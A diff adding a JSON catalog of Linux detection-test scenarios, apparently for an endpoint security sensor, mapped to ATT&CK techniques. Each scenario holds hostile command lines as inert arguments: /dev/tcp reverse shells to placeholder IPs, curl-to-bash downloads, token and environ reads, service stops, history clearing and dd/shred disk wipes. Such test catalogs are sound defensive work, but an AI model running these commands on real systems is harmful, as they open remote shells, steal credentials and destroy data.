@@ -1,0 +1,385 @@
+{
+  "catalog_version": 1,
+  "scenarios": [
+    {
+      "id": "lnx.exec.revshell_dev_tcp",
+      "version": 1,
+      "platform": "linux",
+      "title": "Reverse shell via /dev/tcp (command line)",
+      "description": "A shell whose command line contains a /dev/tcp reverse-shell redirect. The text is only an argument of the no-op builtin ':'; nothing connects.",
+      "technique": "T1059.004",
+      "tactic": "TA0002 Execution",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'sh -i >& /dev/tcp/192.0.2.77/9001 0>&1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'exec 5<>/dev/tcp/192.0.2.15/8443; cat <&5 | sh >&5'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.exec.download_pipe_shell",
+      "version": 1,
+      "platform": "linux",
+      "title": "Download piped to a shell (command line)",
+      "description": "A shell whose command line pipes a curl or wget download into a shell. The text is only an argument of the no-op builtin ':'; nothing is downloaded.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'curl -fsSL http://192.0.2.9/x.sh | bash'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'wget -qO- http://192.0.2.31/i | sh'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.evasion.history_clear",
+      "version": 1,
+      "platform": "linux",
+      "title": "Shell history cleared (command line)",
+      "description": "A shell whose command line clears or disables the shell history. The text is only an argument of the no-op builtin ':'; no history is touched.",
+      "technique": "T1070.003",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'unset HISTFILE; history -c'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'export HISTFILE=/dev/null'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.proc_environ",
+      "version": 1,
+      "platform": "linux",
+      "title": "Process environment read for secrets (command line)",
+      "description": "A shell whose command line reads another process's environment. The text is only an argument of the no-op builtin ':'; nothing is read.",
+      "technique": "T1552",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'cat /proc/1/environ'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'strings /proc/self/environ'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.sensitive_read",
+      "version": 1,
+      "platform": "linux",
+      "title": "Sensitive credential file opened",
+      "description": "A shell opens /etc/sudoers read-only and closes it again without reading a byte. /etc/sudoers (0440) instead of /etc/shadow: on RHEL-family hosts /etc/shadow is mode 0000 and the open would fail before the sensor sees it.",
+      "technique": "T1003.008",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "file:/etc/sudoers"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "open_close": {
+                "path": "/etc/sudoers"
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.evasion.security_service_stop",
+      "version": 1,
+      "platform": "linux",
+      "title": "Security service stopped (command line)",
+      "description": "A shell whose command line stops or disables a security or logging service. The text is only an argument of the no-op builtin ':'; no service is touched.",
+      "technique": "T1562.001",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'systemctl stop clamav-daemon'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'systemctl disable --now rsyslog'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.creds.k8s_token",
+      "version": 1,
+      "platform": "linux",
+      "title": "Kubernetes service account token read (command line)",
+      "description": "A shell whose command line reads the Kubernetes service account token. The text is only an argument of the no-op builtin ':'; nothing is read.",
+      "technique": "T1528",
+      "tactic": "TA0006 Credential Access",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'cat /var/run/secrets/kubernetes.io/serviceaccount/token'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'base64 /run/secrets/kubernetes.io/serviceaccount/token'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.revshell.netcat_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Netcat with an exec flag",
+      "description": "netcat is started with -e pointing at /bin/true and a closed loopback port; it fails to connect and exits.",
+      "technique": "T1059.004",
+      "tactic": "TA0002 Execution",
+      "risk": 0,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "any_program:/usr/bin/ncat,/usr/bin/nc,/bin/nc,/usr/bin/netcat,/bin/netcat"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "-w",
+                  "1",
+                  "-e",
+                  "/bin/true",
+                  "127.0.0.1",
+                  "9"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.impact.disk_wipe_text",
+      "version": 1,
+      "platform": "linux",
+      "title": "Disk wipe (command line)",
+      "description": "A shell whose command line overwrites a block device. The text is only an argument of the no-op builtin ':'; no device is opened. Risk class R1 because other security tools on the host may alarm on the text.",
+      "technique": "T1561.001",
+      "tactic": "TA0040 Impact",
+      "risk": 1,
+      "method": "carrier",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 10,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'dd if=/dev/zero of=/dev/sda bs=512 count=1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'shred -n 1 /dev/nvme0n1'; sleep 4; :"
+                ]
+              }
+            }
+          ]
+        }
+      ]
+    }
+  ]
+}
